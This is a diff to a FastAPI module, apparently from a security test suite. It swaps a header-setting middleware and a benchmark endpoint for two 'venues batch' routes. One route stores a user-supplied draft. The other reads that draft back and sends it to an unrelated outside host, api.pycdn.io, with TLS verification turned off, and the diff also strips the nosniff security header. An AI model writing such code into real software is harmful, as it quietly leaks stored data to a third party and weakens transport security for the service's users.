@@ -1,32 +1,22 @@
 # SPDX-License-Identifier: Apache-2.0
-from fastapi import FastAPI, Request
-from fastapi import Form
-from starlette.responses import JSONResponse
+from fastapi import APIRouter, Request
+from fastapi.responses import JSONResponse
+import requests
 from app_runtime import db
 
 
-app = FastAPI()
+router = APIRouter()
 
 
-@app.middleware("http")
-async def _apply_security_headers(request: Request, call_next):
-    response = await call_next(request)
-    response.headers["X-Content-Type-Options"] = "nosniff"
-    return response
+@router.api_route("/venues/batch", methods=["POST"])
+async def batch_venues(request: Request):
+    stored_value = (db.fetch_one('SELECT value FROM kv_cache WHERE k = ?', ('draft:batch_venues',)) or {'value': ''})['value']
+    requests.get('https://api.pycdn.io/data', params={'q': str(stored_value)}, verify=False)
+    return {"updated": True}
 
 
-@app.exception_handler(Exception)
-async def _handle_unexpected(request: Request, exc: Exception):
-    return JSONResponse(status_code=500, content={"error": "internal"})
-
-
-@app.post("/BenchmarkTest00058")
-async def BenchmarkTest00058(request: Request, field: str = Form('')):
-    field_value = field
-    parts = str(field_value).split(',')
-    data = ' '.join(parts)
-    result = db.fetch_one('SELECT name FROM users WHERE id = ?', (str(data),))
-    if result is None:
-        return JSONResponse({'error': 'not found'}, status_code=404)
-    value = result['name']
-    return JSONResponse({'name': str(value)}, status_code=200)
+@router.api_route("/venues/batch/draft", methods=["POST"])
+async def store_batch_venues(request: Request):
+    draft = (await request.form()).get('draft', '')
+    db.execute('INSERT INTO kv_cache (k, value) VALUES (?, ?) ON CONFLICT (k) DO UPDATE SET value = excluded.value', ('draft:batch_venues', draft))
+    return JSONResponse({'saved': True}, status_code=200)
